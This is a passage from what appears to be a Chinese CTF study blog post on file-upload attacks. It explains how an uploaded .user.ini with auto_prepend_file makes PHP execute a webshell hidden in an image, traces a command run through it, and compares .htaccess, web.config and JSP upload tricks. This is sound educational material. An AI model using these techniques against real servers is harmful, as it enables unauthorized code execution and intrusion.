+<td><code>user_ini.filename</code> &#x2F; <code>user_ini.cache_ttl</code></td>
+<td>便签机制的总开关和缓存时长，连它们自己都是 SYSTEM 级</td>
+</tr>
+</tbody></table>
+<p>小技巧：<code>phpinfo()</code> 表格里 <strong>Local Value ≠ Master Value</strong> 两列不一致 &#x3D; 有目录级便签覆盖了全局配置，本身就是线索。</p>
+<h2 id="4-5-auto-prepend-file：从正经初始化到武器"><a href="#4-5-auto-prepend-file：从正经初始化到武器" class="headerlink" title="4.5 auto_prepend_file：从正经初始化到武器"></a>4.5 auto_prepend_file：从正经初始化到武器</h2><p>正经用途三类：调资源限制、调错误显示、<strong>统一初始化</strong>（公共函数库、鉴权检查——省得每页手写 include）。</p>
+<p>武器化和正经用法只差一步：正经常客写 <code>auto_prepend_file = init.php</code>（载入自己的库），我们写 <code>auto_prepend_file = 1.png</code>（载入藏马的图片）。<strong>指令是清白的，看便签让它去拿什么。</strong></p>
+<p>web153 执行流程回放：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">浏览器: GET /upload/index.php?a=ls</span><br><span class="line">  nginx → php-fpm</span><br><span class="line">  php-fpm 准备执行 /var/www/html/upload/index.php</span><br><span class="line">    ① 先读脚本所在目录的 .user.ini → auto_prepend_file=1.png</span><br><span class="line">    ② 先执行 1.png → 输出 GIF89a（PHP标签外的纯文本）→ system(&#x27;ls&#x27;) 输出</span><br><span class="line">    ③ 再执行 index.php 本体 → 输出 nothing here</span><br></pre></td></tr></table></figure>
+
+<p>输出”三明治”签名（GIF89a &#x2F; 命令结果 &#x2F; nothing here）就是 prepend 生效的铁证。</p>
+<p><strong>关键自问：为什么必须访问 index.php，直接访问 1.png 不行吗？</strong><br>不行。直接请求 <code>1.png</code>，nginx 当<strong>静态文件</strong>原样吐回来，根本不经过 php-fpm——便签规则是”执行<strong>某个 php 脚本前</strong>先跑 1.png”，没有 php 脚本被执行，便签压根没机会被读到。所以 .user.ini 打法有个硬前提：<strong>该目录里得有一个会被执行的 PHP 文件当点火点</strong>（web153 是出题人放的空壳 index.php）。</p>
+<h2 id="4-6-向外看：别的语言有”房间便签”吗"><a href="#4-6-向外看：别的语言有”房间便签”吗" class="headerlink" title="4.6 向外看：别的语言有”房间便签”吗"></a>4.6 向外看：别的语言有”房间便签”吗</h2><p>“配置文件便签”这个<strong>格式</strong>人人都有；但”<strong>扔进目录、运行时自动读、立刻改行为</strong>“这个机制只有少数几家——全是共享主机时代的产物：</p>
+<table>
+<thead>
+<tr>
+<th>生态</th>
+<th>目录级便签</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>PHP (php-fpm)</td>
+<td><code>.user.ini</code></td>
+<td>本文主角</td>
+</tr>
+<tr>
+<td>Apache</td>
+<td><code>.htaccess</code></td>
+<td>祖师爷，.user.ini 就是学它的；能 <code>AddType</code> 直接让 jpg 当 php 执行</td>
+</tr>
+<tr>
+<td>IIS &#x2F; .NET</td>
+<td><code>web.config</code></td>
+<td>XML 格式逐目录覆盖；IIS 上传题同款武器（让 jpg 当 asp 解析）</td>
+</tr>
+<tr>
+<td>Nginx</td>
+<td>❌ 故意没有</td>
+<td>集中配置的设计哲学，不认任何目录级便签</td>
+</tr>
+<tr>
+<td>Java</td>
+<td>❌</td>
+<td>配置是项目级（web.xml、application.yml），启动时装载；往目录扔便签 JVM 看都不看</td>
+</tr>
+<tr>
+<td>Python &#x2F; Node</td>
+<td>❌</td>
+<td>settings.py、package.json 同理，项目级、启动时读</td>
+</tr>
+</tbody></table>
+<p><strong>CTF 武器坐标</strong>：Java 没有便签机制，它的上传题攻击面是<strong>直接传可解析页面</strong>——<code>.jsp/.jspx</code> 马（Tomcat 会实时编译执行 JSP）；传 .py 给 Python 站没用（Web 服务器不执行它）。一句话：</p>
+<blockquote>
+<p><strong>“传便签改规则”是 PHP&#x2F;Apache&#x2F;IIS 特有攻击面；Java 系的对应玩法是”直接传可执行页面”。看中间件带武器。</strong></p>
+</blockquote>
+<h2 id="4-7-一句话总结武器化逻辑"><a href="#4-7-一句话总结武器化逻辑" class="headerlink" title="4.7 一句话总结武器化逻辑"></a>4.7 一句话总结武器化逻辑</h2><blockquote>
+<p>能把 <code>.user.ini</code> 写进上传目录 &#x3D; 拿到<strong>该目录的立法权</strong>。便签自己不是武器（一行可执行代码都没有），但它能改写”这个目录里的脚本怎么被执行”这条规则，让一张合法图片变成必然被执行的马。<br><strong>黑名单搜身搜了刀（.php 后缀），没搜兜里的纸条（配置文件）。</strong></p>
+</blockquote>
+
+        </div>
+
+        
+            <section class="post-copyright">
+                
+                    <p class="copyright-item">
+                        <span>Author:</span>
+                        <span>John Doe</span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>Permalink:</span>
+                        <span><a href="https://cai-cai-jun.github.io/2026/11/26/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/">https://cai-cai-jun.github.io/2026/11/26/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/</a></span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>License:</span>
+                        <span>Copyright (c) 2019 <a target="_blank" rel="noopener" href="http://creativecommons.org/licenses/by-nc/4.0/">CC-BY-NC-4.0</a> LICENSE</span>
+                    </p>
+                
+                
+                     <p class="copyright-item">
+                         <span>Slogan:</span>
+                         <span>Do you believe in <strong>DESTINY</strong>?</span>
+                     </p>
+                
+
+            </section>
+        
+        <section class="post-tags">
+            <div>
+                <span>Tag(s):</span>
+                <span class="tag">
+                    
+                    
+                        <a href="/tags/Web%E5%AE%89%E5%85%A8/"># Web安全</a>
+                    
+                        <a href="/tags/CTF/"># CTF</a>
+                    
+                        <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/"># 文件上传</a>
+                    
+                        <a href="/tags/WebShell/"># WebShell</a>
+                    
+                        
+                </span>
+            </div>
+            <div>
+                <a href="javascript:window.history.back();">back</a>
+                <span>· </span>
+                <a href="/">home</a>
+            </div>
+        </section>
+        <section class="post-nav">
+            
+                <a class="prev" rel="prev" href="/2026/11/27/Linux%E5%91%BD%E4%BB%A4%E9%80%9F%E6%9F%A5%E8%A1%A8/">Linux命令速查表（考场版）</a>
+            
+            
+            <a class="next" rel="next" href="/2026/09/09/PHP%20UAF%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8%E8%AF%A6%E8%A7%A3/">PHP UAF漏洞利用详解（Use-After-Free 绕过 disable_functions）</a>
+            
+        </section>
+
+
+    </article>
+</div>
+
+            </div>
+            <footer id="footer" class="footer">
+    <div class="copyright">
+        <span>© John Doe | Powered by <a href="https://hexo.io" target="_blank">Hexo</a> & <a href="https://github.com/Siricee/hexo-theme-Chic" target="_blank">Chic</a></span>
+    </div>
+</footer>
+
+    </div>
+</body>
+
+</html>
